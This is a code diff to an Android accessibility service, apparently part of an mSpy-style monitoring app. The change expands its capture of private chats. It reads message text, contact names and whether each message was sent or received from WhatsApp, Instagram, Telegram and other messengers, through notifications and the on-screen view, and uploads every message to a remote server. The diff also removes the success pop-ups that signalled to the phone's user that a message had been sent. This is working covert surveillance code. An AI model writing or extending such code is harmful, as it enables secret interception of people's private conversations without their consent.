@@ -1,8 +1,14 @@
 package com.mspy.collector.services;
 
 import android.accessibilityservice.AccessibilityService;
+import android.app.Notification;
+import android.graphics.Rect;
+import android.os.Bundle;
 import android.os.Handler;
 import android.os.Looper;
+import android.os.Parcelable;
+import android.util.DisplayMetrics;
+import android.util.Log;
 import android.view.accessibility.AccessibilityEvent;
 import android.view.accessibility.AccessibilityNodeInfo;
 import android.widget.Toast;
@@ -13,8 +19,15 @@ import java.util.List;
 import java.util.Set;
 import java.util.concurrent.ExecutorService;
 import java.util.concurrent.Executors;
+import java.util.regex.Pattern;
 
 public class AccessibilityCollectorService extends AccessibilityService {
+    private static final String TAG = "MSPY";
+    private static final Pattern SUMMARY_PATTERN = Pattern.compile(
+            "^\\d+\\s+(new\\s+)?(mensagens|messages|conversas|chats).*",
+            Pattern.CASE_INSENSITIVE
+    );
+
     private ApiClient apiClient;
     private final ExecutorService executor = Executors.newSingleThreadExecutor();
     private final Handler mainHandler = new Handler(Looper.getMainLooper());
@@ -30,39 +43,140 @@ public class AccessibilityCollectorService extends AccessibilityService {
         apiClient = new ApiClient(this);
         showToast("♿ Acessibilidade Conectada!");
     }
-    
+
     @Override
     public void onAccessibilityEvent(AccessibilityEvent event) {
         if (event == null || event.getPackageName() == null) return;
-        
+
         String pkg = event.getPackageName().toString();
         if (!isMonitored(pkg)) return;
 
-        // 1. Notificações do WhatsApp / Apps
+        // 1. Notificações: prioriza Notification.extras (EXTRA_TITLE / EXTRA_TEXT)
         if (event.getEventType() == AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED) {
-            if (!event.getText().isEmpty()) {
-                CharSequence text = event.getText().get(0);
-                if (text != null && !text.toString().trim().isEmpty()) {
-                    String sender = extractSender(event);
-                    String msg = text.toString().trim();
-                    sendAppMessage(pkg, sender, msg);
-                }
-            }
+            handleNotificationEvent(pkg, event);
             return;
         }
-        
-        // 2. Mudanças na tela do chat (WhatsApp conversando ativamente - balões de mensagem finalizados)
+
+        // 2. Tela de chat ativa: extrai contato real, texto e direção pela posição na tela
+        AccessibilityNodeInfo root = getRootInActiveWindow();
         AccessibilityNodeInfo source = event.getSource();
-        if (source != null) {
+        AccessibilityNodeInfo searchRoot = source != null ? source : root;
+        if (searchRoot == null) return;
+
+        String sender = extractActiveChatSender(pkg, root);
+        if (isInvalidName(sender)) {
+            sender = "Desconhecido";
+        }
+
+        String[] messageViewIds = new String[]{
+                pkg + ":id/message_text",
+                "com.whatsapp:id/message_text",
+                "com.whatsapp.w4b:id/message_text",
+                "com.instagram.android:id/direct_text_message_text_view"
+        };
+
+        DisplayMetrics dm = getResources().getDisplayMetrics();
+        int screenMidX = dm.widthPixels / 2;
+
+        for (String viewId : messageViewIds) {
             try {
-                List<AccessibilityNodeInfo> messageNodes = source.findAccessibilityNodeInfosByViewId("com.whatsapp:id/message_text");
+                List<AccessibilityNodeInfo> messageNodes = searchRoot.findAccessibilityNodeInfosByViewId(viewId);
                 if (messageNodes != null && !messageNodes.isEmpty()) {
                     for (AccessibilityNodeInfo node : messageNodes) {
                         if (node != null && node.getText() != null) {
                             String msg = node.getText().toString().trim();
-                            if (!msg.isEmpty() && msg.length() > 1) {
-                                String sender = extractSender(event);
-                                sendAppMessage(pkg, sender, msg);
+                            if (msg.length() > 1 && !isNoiseText(msg)) {
+                                String direction = detectDirection(node, screenMidX);
+                                sendAppMessage(pkg, sender, msg, direction);
+                            }
+                        }
+                    }
+                    break;
+                }
+            } catch (Exception ignored) {
+            }
+        }
+    }
+
+    private void handleNotificationEvent(String pkg, AccessibilityEvent event) {
+        String sender = null;
+        String messageText = null;
+
+        Parcelable parcelable = event.getParcelableData();
+        if (parcelable instanceof Notification) {
+            Notification notification = (Notification) parcelable;
+            Bundle extras = notification.extras;
+            if (extras != null) {
+                CharSequence convTitle = extras.getCharSequence(Notification.EXTRA_CONVERSATION_TITLE);
+                CharSequence title = extras.getCharSequence(Notification.EXTRA_TITLE);
+                CharSequence bigText = extras.getCharSequence(Notification.EXTRA_BIG_TEXT);
+                CharSequence text = extras.getCharSequence(Notification.EXTRA_TEXT);
+
+                if (convTitle != null && !convTitle.toString().trim().isEmpty()) {
+                    sender = convTitle.toString().trim();
+                } else if (title != null && !title.toString().trim().isEmpty()) {
+                    sender = title.toString().trim();
+                }
+
+                if (bigText != null && !bigText.toString().trim().isEmpty()) {
+                    messageText = bigText.toString().trim();
+                } else if (text != null && !text.toString().trim().isEmpty()) {
+                    messageText = text.toString().trim();
+                }
+            }
+        }
+
+        // Fallback via event.getText() se Notification.extras não trouxe os campos
+        if (messageText == null && event.getText() != null && !event.getText().isEmpty()) {
+            CharSequence first = event.getText().get(0);
+            if (first != null) {
+                String raw = first.toString().trim();
+                if (raw.contains(":") && sender == null) {
+                    int idx = raw.indexOf(':');
+                    String possibleSender = raw.substring(0, idx).trim();
+                    String possibleBody = raw.substring(idx + 1).trim();
+                    if (!possibleSender.isEmpty() && !possibleBody.isEmpty() && !isInvalidName(possibleSender)) {
+                        sender = possibleSender;
+                        messageText = possibleBody;
+                    }
+                } else if (!isNoiseText(raw)) {
+                    messageText = raw;
+                }
+            }
+        }
+
+        if (messageText == null || isNoiseText(messageText) || SUMMARY_PATTERN.matcher(messageText).matches()) {
+            return;
+        }
+        if (isInvalidName(sender)) {
+            sender = "Desconhecido";
+        }
+
+        sendAppMessage(pkg, sender, messageText, "incoming");
+    }
+
+    private String extractActiveChatSender(String pkg, AccessibilityNodeInfo root) {
+        if (root == null) return null;
+
+        String[] titleViewIds = new String[]{
+                pkg + ":id/conversation_contact_name",
+                "com.whatsapp:id/conversation_contact_name",
+                "com.whatsapp.w4b:id/conversation_contact_name",
+                "com.instagram.android:id/thread_title",
+                "com.instagram.android:id/header_title",
+                "org.telegram.messenger:id/action_bar_title",
+                "org.telegram.messenger.web:id/action_bar_title"
+        };
+
+        for (String viewId : titleViewIds) {
+            try {
+                List<AccessibilityNodeInfo> nodes = root.findAccessibilityNodeInfosByViewId(viewId);
+                if (nodes != null && !nodes.isEmpty()) {
+                    for (AccessibilityNodeInfo node : nodes) {
+                        if (node != null && node.getText() != null) {
+                            String name = node.getText().toString().trim();
+                            if (!isInvalidName(name)) {
+                                return name;
                             }
                         }
                     }
@@ -70,72 +184,89 @@ public class AccessibilityCollectorService extends AccessibilityService {
             } catch (Exception ignored) {
             }
         }
+        return null;
     }
 
-    private void sendAppMessage(String pkg, String sender, String messageText) {
+    private String detectDirection(AccessibilityNodeInfo node, int screenMidX) {
+        try {
+            Rect bounds = new Rect();
+            node.getBoundsInScreen(bounds);
+            if (bounds.width() > 0) {
+                int centerX = (bounds.left + bounds.right) / 2;
+                return centerX > screenMidX ? "outgoing" : "incoming";
+            }
+        } catch (Exception ignored) {
+        }
+        return "incoming";
+    }
+
+    private boolean isInvalidName(String name) {
+        if (name == null) return true;
+        String t = name.trim();
+        if (t.isEmpty() || t.length() < 2) return true;
+        String lower = t.toLowerCase();
+        return lower.equals("whatsapp")
+                || lower.equals("whatsapp business")
+                || lower.equals("telegram")
+                || lower.equals("instagram")
+                || lower.equals("messenger")
+                || lower.equals("online")
+                || lower.equals("desconhecido")
+                || lower.equals("unknown")
+                || lower.contains("visto por último")
+                || lower.contains("digitando")
+                || lower.contains("last seen")
+                || lower.contains("typing");
+    }
+
+    private boolean isNoiseText(String text) {
+        if (text == null) return true;
+        String t = text.trim();
+        if (t.length() < 2) return true;
+        String lower = t.toLowerCase();
+        return lower.equals("whatsapp")
+                || lower.equals("whatsapp business")
+                || lower.equals("telegram")
+                || lower.equals("instagram")
+                || lower.equals("messenger")
+                || lower.equals("online")
+                || lower.equals("digitando...")
+                || lower.equals("verificando mensagens novas");
+    }
+
+    private void sendAppMessage(String pkg, String sender, String messageText, String direction) {
         if (messageText == null || messageText.trim().length() < 2) return;
 
-        // Evita duplicatas e captura de keystrokes parciais
-        String cacheKey = sender + ":" + messageText;
+        String cacheKey = direction + ":" + sender + ":" + messageText;
         synchronized (sentMessagesCache) {
             if (sentMessagesCache.contains(cacheKey)) {
                 return;
             }
-            if (sentMessagesCache.size() > 300) {
+            if (sentMessagesCache.size() > 400) {
                 sentMessagesCache.clear();
             }
             sentMessagesCache.add(cacheKey);
         }
 
-        showToast("📤 WhatsApp: " + messageText);
+        String resolvedApp = appName(pkg);
         JsonObject payload = new JsonObject();
-        payload.addProperty("app_name", appName(pkg));
+        payload.addProperty("app_name", resolvedApp);
         payload.addProperty("package_name", pkg);
         payload.addProperty("contact_name", sender);
         payload.addProperty("sender", sender);
         payload.addProperty("text_content", messageText);
         payload.addProperty("timestamp", System.currentTimeMillis());
-        payload.addProperty("direction", "incoming");
-        
-        android.util.Log.d("MSPY", "Capturada mensagem de " + appName(pkg) + " (" + sender + "): " + messageText);
+        payload.addProperty("direction", direction);
+
+        Log.d(TAG, "Capturada msg de " + resolvedApp + " (" + sender + ") [" + direction + "]: " + messageText);
         executor.execute(() -> {
             boolean sent = apiClient.sendData("/data/apps", payload);
-            if (sent) {
-                showToast("✅ Enviado ao Servidor!");
-            } else {
-                showToast("❌ Erro ao Enviar");
+            if (!sent) {
+                showToast("❌ Erro ao Enviar msg de " + resolvedApp);
             }
         });
     }
-    
-    private String extractSender(AccessibilityEvent event) {
-        if (event == null) return "Desconhecido";
-        
-        if (!event.getText().isEmpty() && event.getText().size() > 1) {
-            CharSequence first = event.getText().get(0);
-            if (first != null && !first.toString().trim().isEmpty()) {
-                String val = first.toString().trim();
-                if (!val.equals("Online") && !val.contains("visto por último") && !val.contains("digitando...")) {
-                    return val;
-                }
-            }
-        }
-        
-        AccessibilityNodeInfo root = getRootInActiveWindow();
-        if (root != null) {
-            try {
-                List<AccessibilityNodeInfo> nodes = root.findAccessibilityNodeInfosByViewId("com.whatsapp:id/conversation_contact_name");
-                if (nodes != null && !nodes.isEmpty() && nodes.get(0).getText() != null) {
-                    String name = nodes.get(0).getText().toString().trim();
-                    if (!name.isEmpty()) return name;
-                }
-            } catch (Exception ignored) {
-            }
-        }
-        
-        return "Desconhecido";
-    }
-    
+
     private boolean isMonitored(String pkg) {
         if (pkg == null) return false;
         String lower = pkg.toLowerCase();
@@ -148,7 +279,7 @@ public class AccessibilityCollectorService extends AccessibilityService {
                lower.contains("viber") ||
                lower.contains("line");
     }
-    
+
     private String appName(String pkg) {
         if (pkg == null) return "Unknown";
         String lower = pkg.toLowerCase();
@@ -162,7 +293,7 @@ public class AccessibilityCollectorService extends AccessibilityService {
         if (lower.contains("line")) return "LINE";
         return pkg;
     }
-    
+
     @Override
     public void onInterrupt() {}
 
